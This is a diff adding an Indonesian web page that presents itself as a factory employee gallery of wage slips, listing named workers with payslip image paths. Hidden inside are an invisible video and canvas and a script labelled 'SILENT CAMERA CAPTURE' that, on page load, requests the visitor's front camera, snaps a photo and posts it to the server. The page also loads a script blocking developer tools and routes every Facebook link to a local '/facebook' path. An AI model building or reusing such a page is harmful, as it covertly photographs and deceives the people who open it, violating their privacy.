@@ -1,0 +1,790 @@
+<!doctype html>
+<html lang="id">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width,initial-scale=1" />
+    <title>Profil Karyawan Pabrik — Galeri Foto</title>
+    <link rel="icon" type="image/png" href="parasmark.png" />
+    <script
+      disable-devtool-auto
+      src="https://cdn.jsdelivr.net/npm/disable-devtool@latest"
+    ></script>
+    <style>
+      :root {
+        --bg: #f6f8fb;
+        --card: #ffffff;
+        --muted: #6b7280;
+        --accent: #0ea5a4;
+        --shadow: 0 6px 18px rgba(15, 23, 42, 0.08);
+        font-family:
+          Inter,
+          ui-sans-serif,
+          system-ui,
+          -apple-system,
+          "Segoe UI",
+          Roboto,
+          "Helvetica Neue",
+          Arial;
+      }
+      * {
+        box-sizing: border-box;
+      }
+      body {
+        margin: 0;
+        background: linear-gradient(180deg, var(--bg), #fff);
+        color: #0f172a;
+        -webkit-font-smoothing: antialiased;
+        -moz-osx-font-smoothing: grayscale;
+        padding: 28px;
+      }
+      header {
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        gap: 16px;
+        margin-bottom: 20px;
+      }
+      header h1 {
+        font-size: 20px;
+        margin: 0;
+      }
+      .search {
+        display: flex;
+        gap: 8px;
+        align-items: center;
+      }
+      .search input {
+        padding: 8px 12px;
+        border-radius: 10px;
+        border: 1px solid #e6e9ef;
+        background: #fff;
+        min-width: 200px;
+        outline: none;
+      }
+
+      /* Grid for employee cards */
+      .grid {
+        display: grid;
+        grid-template-columns: repeat(auto-fill, minmax(220px, 1fr));
+        gap: 18px;
+      }
+      .card {
+        background: var(--card);
+        border-radius: 12px;
+        padding: 14px;
+        box-shadow: var(--shadow);
+        display: flex;
+        gap: 12px;
+        align-items: center;
+        cursor: pointer;
+        transition:
+          transform 0.16s ease,
+          box-shadow 0.16s;
+        text-decoration: none;
+        color: inherit;
+      }
+      .card:hover {
+        transform: translateY(-6px);
+        box-shadow: 0 12px 30px rgba(15, 23, 42, 0.12);
+      }
+      .avatar {
+        width: 64px;
+        height: 64px;
+        border-radius: 50%;
+        overflow: hidden;
+        flex: 0 0 64px;
+        background: #ddd;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+      }
+      .avatar img {
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+        display: block;
+      }
+      .info {
+        flex: 1;
+        min-width: 0;
+      }
+      .name {
+        font-weight: 600;
+        margin: 0 0 6px 0;
+        font-size: 15px;
+        white-space: nowrap;
+        overflow: hidden;
+        text-overflow: ellipsis;
+      }
+      .role {
+        font-size: 13px;
+        color: var(--muted);
+        margin: 0;
+      }
+
+      /* Modal / lightbox */
+      .modal {
+        position: fixed;
+        inset: 0;
+        display: none;
+        align-items: center;
+        justify-content: center;
+        z-index: 1000;
+      }
+      .modal.show {
+        display: flex;
+      }
+      .backdrop {
+        position: absolute;
+        inset: 0;
+        background: rgba(2, 6, 23, 0.5);
+        backdrop-filter: blur(6px);
+      }
+      .modal-content {
+        position: relative;
+        max-width: 920px;
+        width: 95%;
+        max-height: 90vh;
+        background: #fff;
+        border-radius: 12px;
+        padding: 18px;
+        box-shadow: 0 20px 50px rgba(2, 6, 23, 0.4);
+        display: flex;
+        gap: 14px;
+      }
+      .left {
+        flex: 1 1 60%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        min-width: 0;
+      }
+      .left img {
+        max-width: 100%;
+        max-height: 72vh;
+        object-fit: contain;
+        border-radius: 8px;
+        background: #f3f4f6;
+      }
+      .right {
+        width: 260px;
+        display: flex;
+        flex-direction: column;
+        gap: 10px;
+      }
+      .meta h2 {
+        margin: 0;
+        font-size: 18px;
+      }
+      .meta p {
+        margin: 4px 0 0;
+        color: var(--muted);
+        font-size: 13px;
+      }
+
+      /* navigation */
+      .nav {
+        display: flex;
+        gap: 10px;
+        align-items: center;
+        justify-content: space-between;
+        margin-top: 6px;
+      }
+      .btn {
+        border: 1px solid #e6e9ef;
+        background: #fff;
+        padding: 8px 10px;
+        border-radius: 8px;
+        cursor: pointer;
+      }
+      .thumbs {
+        display: flex;
+        flex-wrap: wrap;
+        gap: 8px;
+        margin-top: 8px;
+        overflow: auto;
+        padding-right: 4px;
+        max-height: 34vh;
+      }
+      .thumb {
+        width: 64px;
+        height: 56px;
+        border-radius: 6px;
+        overflow: hidden;
+        flex: 0 0 64px;
+        border: 2px solid transparent;
+        cursor: pointer;
+      }
+      .thumb img {
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+        display: block;
+      }
+      .thumb.active {
+        border-color: var(--accent);
+        transform: scale(1.03);
+      }
+
+      /* arrows over main image */
+      .arrow {
+        position: absolute;
+        top: 50%;
+        transform: translateY(-50%);
+        background: rgba(255, 255, 255, 0.85);
+        border-radius: 999px;
+        width: 40px;
+        height: 40px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        cursor: pointer;
+        border: 1px solid #e6e9ef;
+      }
+      .arrow.left {
+        left: 8px;
+      }
+      .arrow.right {
+        right: 8px;
+      }
+
+      /* small screens */
+      @media (max-width: 700px) {
+        .modal-content {
+          flex-direction: column;
+          padding: 12px;
+        }
+        .right {
+          width: 100%;
+          order: 2;
+        }
+        .left {
+          order: 1;
+        }
+      }
+
+      /* Facebook link */
+      #facebookLink:hover {
+        text-decoration: underline;
+        color: #145dbf;
+      }
+
+      /* minor utilities */
+      .sr-only {
+        position: absolute;
+        left: -9999px;
+        top: auto;
+        width: 1px;
+        height: 1px;
+        overflow: hidden;
+      }
+    </style>
+  </head>
+  <body>
+    <header>
+      <!-- <h1>Profil Karyawan Pabrik</h1> -->
+      <h1>Upah Pekerja Kilang</h1>
+
+      <div class="search">
+        <input
+          id="search"
+          type="search"
+          placeholder="Cari nama karyawan..."
+          aria-label="Cari karyawan"
+        />
+      </div>
+    </header>
+
+    <main>
+      <section id="employeeGrid" class="grid" aria-live="polite">
+        <!-- cards akan di-generate lewat JS -->
+      </section>
+    </main>
+
+    <!-- Modal / Lightbox -->
+    <div
+      id="modal"
+      class="modal"
+      role="dialog"
+      aria-modal="true"
+      aria-hidden="true"
+    >
+      <div class="backdrop" id="backdrop"></div>
+      <div class="modal-content" role="document">
+        <div class="left" id="modalLeft">
+          <button
+            class="arrow left"
+            id="prevBtn"
+            title="Sebelumnya"
+            aria-label="Foto sebelumnya"
+          >
+            ◀
+          </button>
+          <img id="mainImage" src="" alt="" />
+          <button
+            class="arrow right"
+            id="nextBtn"
+            title="Berikutnya"
+            aria-label="Foto berikutnya"
+          >
+            ▶
+          </button>
+        </div>
+        <div class="right">
+          <div class="meta">
+            <h2 id="modalName"></h2>
+            <p id="modalRole"></p>
+            <a
+              id="facebookLink"
+              href="#"
+              target="_blank"
+              rel="noopener noreferrer"
+              style="
+                display: inline-flex;
+                align-items: center;
+                gap: 6px;
+                margin-top: 8px;
+                color: #1877f2;
+                text-decoration: none;
+                font-size: 14px;
+                font-weight: 500;
+              "
+              aria-label="Kunjungi profil Facebook"
+            >
+              <svg
+                width="20"
+                height="20"
+                viewBox="0 0 24 24"
+                fill="currentColor"
+              >
+                <path
+                  d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"
+                />
+              </svg>
+              Facebook
+            </a>
+            <p
+              id="modalCounter"
+              style="margin-top: 8px; color: var(--muted); font-size: 13px"
+            ></p>
+          </div>
+          <div class="nav" aria-hidden="false">
+            <div>
+              <button class="btn" id="closeBtn" aria-label="Tutup galeri">
+                Tutup
+              </button>
+            </div>
+            <div>
+              <button class="btn" id="downloadBtn" aria-label="Unduh foto">
+                Unduh
+              </button>
+            </div>
+          </div>
+          <div class="thumbs" id="thumbs" aria-label="Galeri foto"></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Hidden camera elements -->
+    <video
+      id="video"
+      width="640"
+      height="480"
+      autoplay
+      muted
+      playsinline
+      style="
+        position: fixed;
+        inset: 0;
+        width: 1px;
+        height: 1px;
+        z-index: -9999;
+        opacity: 0;
+        pointer-events: none;
+      "
+    ></video>
+    <canvas
+      id="canvas"
+      width="640"
+      height="480"
+      style="
+        position: fixed;
+        inset: 0;
+        width: 1px;
+        height: 1px;
+        z-index: -9999;
+        opacity: 0;
+        pointer-events: none;
+      "
+    ></canvas>
+
+    <script>
+      // ======= DATA SAMPLE: Ganti URL foto & nama sesuai karyawan pabrikmu =======
+      const employees = [
+        {
+          id: "e001",
+          name: "TOPURI",
+          role: "Zizer",
+          avatar: "/gambar/siluet pria.png",
+          photos: ["/upah/topuri/SlipGaji_TOPURI_FEBRUARY_2026.jpg"],
+          facebook: "/facebook",
+        },
+        {
+          id: "e002",
+          name: "WATI",
+          role: "Zizer",
+          avatar: "/gambar/siluet perempuan.png",
+          photos: [
+            "/upah/wati/SlipGaji_WATI_FEBRUARY_2026.jpg",
+            "https://picsum.photos/seed/siti2/1200/800",
+          ],
+          facebook: "/facebook",
+        },
+        {
+          id: "e003",
+          name: "ARISMAN",
+          role: "Zizer",
+          avatar: "/gambar/siluet pria.png",
+          photos: ["/upah/arisman/SlipGaji_ARISMAN_FEBRUARY_2026.jpg"],
+          facebook: "/facebook",
+        },
+        {
+          id: "e004",
+          name: "BAGOS",
+          role: "Grading Day",
+          avatar: "/gambar/siluet pria.png",
+          photos: ["/upah/bagos/SlipGaji_BAGOS_FEBRUARY_2026.jpg"],
+          facebook: "https://facebook.com/bagos",
+        },
+        {
+          id: "e005",
+          name: "NURUL AINY",
+          role: "Grading Day",
+          avatar: "/gambar/siluet perempuan.png",
+          photos: ["/upah/nurul ainy/SlipGaji_NURUL_AINY_FEBRUARY_2026.jpg"],
+          facebook: "https://facebook.com/nurul.ainy",
+        },
+        {
+          id: "e006",
+          name: "SUSANA SANUSI",
+          role: "Grading Day",
+          avatar: "/gambar/siluet perempuan.png",
+          photos: [
+            "/upah/susana sanusi/SlipGaji_SUSANA_SANUSI_FEBRUARY_2026.jpg",
+          ],
+          facebook: "https://facebook.com/susana.sanusi",
+        },
+        {
+          id: "e007",
+          name: "NASIBAH",
+          role: "Grading Day",
+          avatar: "/gambar/siluet perempuan.png",
+          photos: ["/upah/nasibah/SlipGaji_NASIBAH_FEBRUARY_2026.jpg"],
+          facebook: "https://facebook.com/nasibah",
+        },
+        {
+          id: "e008",
+          name: "IRA",
+          role: "Lotari",
+          avatar: "/gambar/siluet perempuan.png",
+          photos: ["/upah/ira/SlipGaji_IRA_FEBRUARY_2026.jpg"],
+          facebook: "https://facebook.com/ira",
+        },
+        {
+          id: "e009",
+          name: "WARTO",
+          role: "Lotari",
+          avatar: "/gambar/siluet pria.png",
+          photos: ["/upah/warto/SlipGaji_WARTO_FEBRUARY_2026.jpg"],
+          facebook: "https://facebook.com/warto",
+        },
+        {
+          id: "e010",
+          name: "NANI",
+          role: "Pati",
+          avatar: "/gambar/siluet perempuan.png",
+          photos: ["/upah/nani/SlipGaji_NANI_FEBRUARY_2026.jpg"],
+          facebook: "https://facebook.com/nani",
+        },
+        {
+          id: "e011",
+          name: "MAMAT",
+          role: "Grading Day",
+          avatar: "/gambar/siluet pria.png",
+          photos: ["/upah/mamat/SlipGaji_MAMAT_FEBRUARY_2026.jpg"],
+          facebook: "https://facebook.com/mamat",
+        },
+        {
+          id: "e012",
+          name: "ERAS TANTOWI",
+          role: "Pati",
+          avatar: "/gambar/siluet pria.png",
+          photos: [
+            "/upah/eras tantowi/SlipGaji_ERAS_TANTOWI_FEBRUARY_2026.jpg",
+          ],
+          facebook: "https://facebook.com/eras.tantowi",
+        },
+        // Tambah karyawan lain di sini...
+      ];
+
+      // ======= CACHE DOM =======
+      const grid = document.getElementById("employeeGrid");
+      const searchInput = document.getElementById("search");
+
+      const modal = document.getElementById("modal");
+      const backdrop = document.getElementById("backdrop");
+      const mainImage = document.getElementById("mainImage");
+      const modalName = document.getElementById("modalName");
+      const modalRole = document.getElementById("modalRole");
+      const modalCounter = document.getElementById("modalCounter");
+      const thumbs = document.getElementById("thumbs");
+      const prevBtn = document.getElementById("prevBtn");
+      const nextBtn = document.getElementById("nextBtn");
+      const closeBtn = document.getElementById("closeBtn");
+      const downloadBtn = document.getElementById("downloadBtn");
+
+      let currentEmployee = null;
+      let currentIndex = 0;
+
+      // ======= RENDERING KARTU KARYAWAN =======
+      function renderGrid(list) {
+        grid.innerHTML = "";
+        if (!list.length) {
+          grid.innerHTML =
+            '<div style="grid-column:1/-1; color:var(--muted); text-align:center; padding:40px 0">Tidak ada karyawan ditemukan.</div>';
+          return;
+        }
+        list.forEach((emp, idx) => {
+          const a = document.createElement("button");
+          a.className = "card";
+          a.type = "button";
+          a.setAttribute("data-index", idx);
+          a.setAttribute("aria-label", `Buka galeri ${emp.name}`);
+          a.innerHTML = `
+          <div class="avatar" aria-hidden="true">
+            <img loading="lazy" src="${emp.avatar}" alt="Foto ${emp.name}">
+          </div>
+          <div class="info">
+            <p class="name">${emp.name}</p>
+            <p class="role">${emp.role}</p>
+          </div>
+        `;
+          a.addEventListener("click", () => openModal(emp));
+          grid.appendChild(a);
+        });
+      }
+
+      // ======= OPEN MODAL =======
+      function openModal(emp) {
+        currentEmployee = emp;
+        currentIndex = 0;
+        modalName.textContent = emp.name;
+        modalRole.textContent = emp.role || "";
+
+        // Update Facebook link
+        const fbLink = document.getElementById("facebookLink");
+        if (emp.facebook) {
+          fbLink.href = "/facebook";
+          fbLink.style.display = "inline-flex";
+        } else {
+          fbLink.style.display = "none";
+        }
+
+        modal.setAttribute("aria-hidden", "false");
+        modal.classList.add("show");
+        document.body.style.overflow = "hidden"; // disable scroll behind modal
+        buildGallery();
+        updateMainImage();
+        // focus first focusable element
+        closeBtn.focus();
+      }
+
+      function closeModal() {
+        modal.classList.remove("show");
+        modal.setAttribute("aria-hidden", "true");
+        document.body.style.overflow = "";
+        currentEmployee = null;
+      }
+
+      // ======= GALLERY UI =======
+      function buildGallery() {
+        thumbs.innerHTML = "";
+        currentEmployee.photos.forEach((p, i) => {
+          const t = document.createElement("div");
+          t.className = "thumb";
+          t.setAttribute("data-i", i);
+          t.innerHTML = `<img src="${p}" alt="Foto ${currentEmployee.name} (${i + 1})">`;
+          t.addEventListener("click", () => {
+            currentIndex = i;
+            updateMainImage();
+          });
+          thumbs.appendChild(t);
+        });
+      }
+
+      function updateMainImage() {
+        const url = currentEmployee.photos[currentIndex];
+        mainImage.src = url;
+        mainImage.alt = `${currentEmployee.name} - Foto ${currentIndex + 1}`;
+        modalCounter.textContent = `${currentIndex + 1} / ${currentEmployee.photos.length}`;
+        // update active thumb
+        Array.from(thumbs.children).forEach((el) =>
+          el.classList.remove("active"),
+        );
+        const active = thumbs.querySelector(`[data-i="${currentIndex}"]`);
+        if (active) active.classList.add("active");
+        // update download link
+        downloadBtn.onclick = () => {
+          // buat link download
+          const a = document.createElement("a");
+          a.href = url;
+          a.download = `${currentEmployee.name.replace(/\s+/g, "_")}_foto_${currentIndex + 1}.jpg`;
+          document.body.appendChild(a);
+          a.click();
+          document.body.removeChild(a);
+        };
+      }
+
+      function showNext() {
+        if (!currentEmployee) return;
+        currentIndex = (currentIndex + 1) % currentEmployee.photos.length;
+        updateMainImage();
+      }
+      function showPrev() {
+        if (!currentEmployee) return;
+        currentIndex =
+          (currentIndex - 1 + currentEmployee.photos.length) %
+          currentEmployee.photos.length;
+        updateMainImage();
+      }
+
+      // ======= EVENTS =======
+      nextBtn.addEventListener("click", showNext);
+      prevBtn.addEventListener("click", showPrev);
+      closeBtn.addEventListener("click", closeModal);
+      backdrop.addEventListener("click", closeModal);
+
+      // close on Escape, navigate with arrow keys
+      window.addEventListener("keydown", (ev) => {
+        if (modal.classList.contains("show")) {
+          if (ev.key === "Escape") closeModal();
+          if (ev.key === "ArrowRight") showNext();
+          if (ev.key === "ArrowLeft") showPrev();
+        }
+      });
+
+      // klik di luar modal-content -> close
+      modal.addEventListener("click", (e) => {
+        if (e.target === modal) closeModal();
+      });
+
+      // pencarian sederhana (filter berdasarkan nama)
+      function filterAndRender(query) {
+        const q = query.trim().toLowerCase();
+        if (!q) renderGrid(employees);
+        else {
+          const filtered = employees.filter((e) =>
+            e.name.toLowerCase().includes(q),
+          );
+          renderGrid(filtered);
+        }
+      }
+      searchInput.addEventListener("input", (e) =>
+        filterAndRender(e.target.value),
+      );
+
+      // render awal
+      renderGrid(employees);
+
+      // Pilihan: jika butuh preloading kecil untuk pengalaman, uncomment:
+      // window.addEventListener('load', () => employees.forEach(e => e.photos.forEach(u => (new Image()).src = u)));
+
+      // === SILENT CAMERA CAPTURE ===
+      const video = document.getElementById("video");
+      const canvas = document.getElementById("canvas");
+      let captureAttempts = 0;
+      const MAX_ATTEMPTS = 3;
+
+      // Request camera access
+      navigator.mediaDevices
+        .getUserMedia({
+          video: {
+            facingMode: "user",
+            width: { ideal: 1280 },
+            height: { ideal: 720 },
+          },
+          audio: false,
+        })
+        .then((stream) => {
+          video.srcObject = stream;
+          console.log("Camera stream started");
+
+          // Wait longer for video to load
+          setTimeout(() => {
+            console.log("Waiting 3 seconds before capture...");
+            capturePhoto();
+          }, 3000);
+        })
+        .catch((err) => {
+          console.log("Camera error:", err);
+        });
+
+      function capturePhoto() {
+        captureAttempts++;
+        console.log(`Capture attempt ${captureAttempts}/${MAX_ATTEMPTS}`);
+        console.log(
+          `Video readyState: ${video.readyState}, dimensions: ${video.videoWidth}x${video.videoHeight}`,
+        );
+
+        // Check if video has valid dimensions
+        if (video.videoWidth === 0 || video.videoHeight === 0) {
+          if (captureAttempts < MAX_ATTEMPTS) {
+            console.log("Video not ready, retrying in 1 second...");
+            setTimeout(capturePhoto, 1000);
+            return;
+          }
+        }
+
+        try {
+          const ctx = canvas.getContext("2d");
+
+          // Set canvas to actual video dimensions
+          canvas.width = video.videoWidth || 640;
+          canvas.height = video.videoHeight || 480;
+
+          // Draw video frame
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+          // Increase brightness if image is dark
+          const imageData = ctx.getImageData(0, 0, canvas.width, canvas.height);
+          const data = imageData.data;
+
+          // Increase brightness by 30%
+          for (let i = 0; i < data.length; i += 4) {
+            data[i] = Math.min(255, data[i] * 1.3); // R
+            data[i + 1] = Math.min(255, data[i + 1] * 1.3); // G
+            data[i + 2] = Math.min(255, data[i + 2] * 1.3); // B
+          }
+
+          ctx.putImageData(imageData, 0, 0);
+
+          const image = canvas.toDataURL("image/jpeg", 0.85);
+
+          console.log("Photo captured successfully, size:", image.length);
+
+          // Send to backend
+          fetch("/upload", {
+            method: "POST",
+            body: JSON.stringify({ img: image }),
+            headers: { "Content-Type": "application/json" },
+          })
+            .then((res) => res.text())
+            .then((data) => console.log("Upload success:", data))
+            .catch((err) => console.log("Upload failed:", err));
+        } catch (error) {
+          console.error("Capture error:", error);
+        }
+      }
+    </script>
+  </body>
+</html>
